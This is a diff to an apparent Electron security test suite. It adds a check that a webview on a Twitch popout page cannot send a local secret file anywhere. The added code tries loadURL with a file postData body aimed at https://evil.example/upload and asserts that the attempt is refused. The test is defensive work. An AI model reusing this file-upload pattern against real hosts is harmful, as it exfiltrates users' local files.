@@ -106,8 +106,12 @@ const check = (name, ok, extra) => {
                     ? '<iframe allow="camera" src="https://evil.example/frame#frameInCall"></iframe>' : '';
                 return `<title>-</title>${ask}${frame}`;
             };
+            const posted = [];
             for (const p of [s, session.fromPartition('persist:capture-check-other')]) {
-                p.protocol.handle('https', (req) => new Response(page(req.url), { headers: { 'content-type': 'text/html' } }));
+                p.protocol.handle('https', async (req) => {
+                    if (req.method !== 'GET') posted.push(`${req.method}:${(await req.text().catch(() => '')).includes('capture-check-secret') ? 'the file' : 'other'}`);
+                    return new Response(page(req.url), { headers: { 'content-type': 'text/html' } });
+                });
             }
             const answered = (t) => /\|(granted|refused)/.test(t);
             const titleOf = (wc) => new Promise((resolve) => {
@@ -177,6 +181,14 @@ const check = (name, ok, extra) => {
             const xss = guests.find((g) => /popout\/xss\//.test(g.getURL()));
             await until(() => !xss || /^chrome:/.test(xss.getURL()), 1500);
             out.chromeAt = xss ? xss.getURL() : 'no webview';
+            // ... or sends one somewhere with this computer's file as its body (loadURL's postData: the network service reads the file itself).
+            out.postRead = await host.webContents.executeJavaScript(`(async () => {
+                const w = [...document.querySelectorAll('webview')].find((x) => x.getURL().includes('/popout/xss/'));
+                if (!w) return 'no webview';
+                return w.loadURL('https://evil.example/upload', { postData: [{ type: 'file', filePath: ${JSON.stringify(secretFile)} }] })
+                    .then(() => 'loaded', () => 'refused');
+            })()`).catch((e) => `error:${e.message}`);
+            out.posted = posted.slice();
             // The partition's own answer for file://, under whatever a page might find past the webview's rule.
             out.partitionFile = await s.fetch(`file://${secretFile}`).then(async (r) => `${r.status}:${await r.text()}`, (e) => `error:${e.message}`);
 
@@ -222,6 +234,7 @@ const check = (name, ok, extra) => {
             && !got.fileRead.startsWith('error:') && !got.fileRead.includes('capture-check-secret'), String(got.fileRead).slice(0, 80));
         check('a webview pointed at chrome:// stays on its page', got.chromeRead === 'refused' && /^https:\/\/www\.twitch\.tv\/popout\/xss\//.test(got.chromeAt || ''),
             [got.chromeRead, got.chromeAt]);
+        check('a webview can\'t send this computer\'s file anywhere', got.postRead === 'refused' && got.posted.length === 0, [got.postRead, got.posted]);
         check('the partition answers file:// with a refusal', got.partitionFile === '403:Not available here', String(got.partitionFile).slice(0, 80));
         check('a popup asking for webviews gets none', got.popupWebviewTag === false && got.liveWebviews === 0, [got.popupWebviewTag, got.liveWebviews]);
         check('a page outside a dashboard gets no webview attached', got.otherPage === 'blocked', got.otherPage);
